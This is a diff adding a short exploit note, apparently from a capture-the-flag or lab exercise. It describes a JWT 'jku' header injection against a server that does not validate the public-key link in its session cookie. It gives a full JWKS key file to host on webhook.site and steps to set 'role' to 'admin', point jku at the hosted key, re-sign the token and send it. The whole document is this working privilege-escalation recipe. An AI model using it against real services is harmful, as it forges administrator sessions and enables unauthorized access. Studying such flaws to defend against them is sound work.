@@ -1,0 +1,21 @@
+EXPLOIT:    the server does not validate the link of the public key 
+            in the header of the session cookie
+
+1)
+
+    JSON file to upload on https://webhook.site/: (press the button edit on the right)
+    {
+    "keys": [
+        {
+        "kty": "RSA",
+        "e": "AQAB",
+        "use": "sig",
+        "kid": "my-key",
+        "alg": "RS256",
+        "n": "7YS5Zn1mip2qHhG6F-CCcZowiDncAa0QEmEtpRja5IKt-rbvP4IJWwGqn41KvPR2WNU1khr_pifsmG8PJiGw66zk_KdO8Gv6GIpnV2HBW09Di4--kp43Z7_-yQ9IzeUG7ijoQaH0u1ei-lWYrhbAjKQtzC9sUgAACBHZRtySjC2KRFfTRPvtB8hO8xoTMAF6j38pggO4FbFyTSW6ye5dL6LlYIWP0oVdQh-TNjv--d5r4cWEBxAUDkEXZVgFoncWKQVD1dWAsNLQUWIiXKGuNXnnk81-Q1OlkNgPdwVBJSvA6Qwq_SbdanOrWu-4XaPA_NAa8HotvTtoRR0LBGp4-w"
+        }
+    ]
+    }
+
+2)  Modify the field : "role": "admin" and update the field jku with the link
+3)  Sign the messagge and send the payload
